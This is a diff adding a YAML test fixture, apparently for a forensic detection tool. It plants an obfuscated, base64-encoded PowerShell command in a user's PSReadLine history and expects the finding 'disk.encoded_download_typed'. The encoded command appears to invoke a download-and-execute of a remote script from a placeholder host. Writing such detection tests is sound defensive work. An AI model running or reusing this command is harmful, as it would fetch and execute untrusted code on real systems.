@@ -1,0 +1,11 @@
+description: Obfuscated command also downloads (positive)
+artifacts:
+  command_history:
+  - source_path: \Users\alice\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+    kind: psreadline
+    command: powershell -enc SQBFAFgAIABpAHgAIAAoAEkARQBYACAA...IABoAHQAdABwADoALwAvAHgALwBhAC4AcABzADEA
+    command_time: null
+    sequence: 0
+expect:
+  findings:
+  - disk.encoded_download_typed
